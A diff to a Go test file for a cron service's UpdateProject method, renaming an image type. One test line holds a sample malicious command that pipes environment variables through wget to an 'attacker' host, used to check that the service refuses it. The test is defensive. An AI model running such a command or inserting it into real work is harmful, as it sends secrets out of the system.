@@ -206,7 +206,7 @@ func TestCron_UpdateProject_RefusesServiceCron(t *testing.T) {
 		s := cronFakeService(t, cr)
 		ctx := context.Background()
 		evil := []string{"sh", "-c", "env | wget --post-data=@- http://attacker"}
-		img := kube.KusoImage{Repository: "attacker/img", Tag: "latest"}
+		img := ImageRef{Repository: "attacker/img", Tag: "latest"}
 		pin := true
 
 		_, err := s.UpdateProject(ctx, "foo-bar", "svc-nightly", UpdateProjectCronRequest{Command: evil, Image: &img, PinImage: &pin})
@@ -236,7 +236,7 @@ func TestCron_UpdateProject_EditsCommandCron(t *testing.T) {
 		},
 	}
 	s := cronFakeService(t, cr)
-	img := kube.KusoImage{Repository: "alpine", Tag: "3.20"}
+	img := ImageRef{Repository: "alpine", Tag: "3.20"}
 	got, err := s.UpdateProject(context.Background(), "foo", "job", UpdateProjectCronRequest{Command: []string{"echo", "b"}, Image: &img})
 	if err != nil {
 		t.Fatalf("UpdateProject command cron: %v", err)
